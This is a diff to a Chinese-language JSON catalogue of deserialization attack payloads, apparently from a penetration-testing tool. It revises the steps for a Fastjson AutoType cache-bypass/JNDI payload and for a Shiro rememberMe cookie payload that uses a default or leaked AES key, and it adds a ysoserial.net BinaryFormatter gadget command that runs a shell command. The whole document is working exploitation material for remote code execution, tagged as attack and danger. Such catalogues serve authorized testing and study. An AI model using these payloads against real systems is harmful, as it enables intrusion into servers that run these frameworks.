@@ -2,7 +2,7 @@
   "kind": "payload",
   "version": 1,
   "group": "反序列化",
-  "categories": ["Java 系", "PHP 系", "Python 系", "Node 系", "检测与辅助"],
+  "categories": ["Java 系","PHP 系","Python 系","Node 系","检测与辅助",".NET 系"],
   "items": [
     {
       "id": "deser-java-dnslog",
@@ -152,7 +152,7 @@
       "title": "Fastjson 1.2.47 缓存绕过",
       "category": "Java 系",
       "code": "{\"@type\":\"java.lang.Class\",\"val\":\"com.sun.rowset.JdbcRowSetImpl\"}",
-      "desc": "先用 java.lang.Class 把目标类写入 AutoType 缓存，再发送 JdbcRowSetImpl 触发 JNDI；适用于 1.2.47 等旧版本。",
+      "desc": "本条只是第一步：先用 java.lang.Class 把目标类写入 AutoType 缓存，必须紧接着发送 JdbcRowSetImpl 载荷才会触发 JNDI；单独发送不生效。",
       "tags": [
         "deser",
         "fastjson",
@@ -201,7 +201,7 @@
       "title": "Shiro rememberMe 反序列化",
       "category": "Java 系",
       "code": "Cookie: rememberMe={{payload_base64}}",
-      "desc": "用 ysoserial 生成链后 Base64 放入 Cookie；若目标仍使用默认或弱 AES 密钥即可触发。",
+      "desc": "Shiro 的 rememberMe 是 AES-CBC 加密后再 Base64，不是把 ysoserial 输出直接 Base64；需用目标默认或泄露的 key 加密序列化数据，再放入 Cookie。",
       "tags": [
         "deser",
         "shiro",
@@ -227,6 +227,21 @@
       "vars": [],
       "risk": "attack",
       "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "deser-dotnet-ysoserial",
+      "title": ".NET BinaryFormatter 载荷生成",
+      "category": ".NET 系",
+      "code": "ysoserial.exe -g TypeConfuseDelegate -f BinaryFormatter -c \"calc\" > payload.bin",
+      "desc": "针对 .NET BinaryFormatter 反序列化入口生成载荷，gadget 与 formatter 需匹配目标；calc 仅为示例命令，替换为授权测试命令。",
+      "tags": [
+        "deserialization",
+        "dotnet",
+        "ysoserial"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "ysoserial.net"
     }
   ]
 }
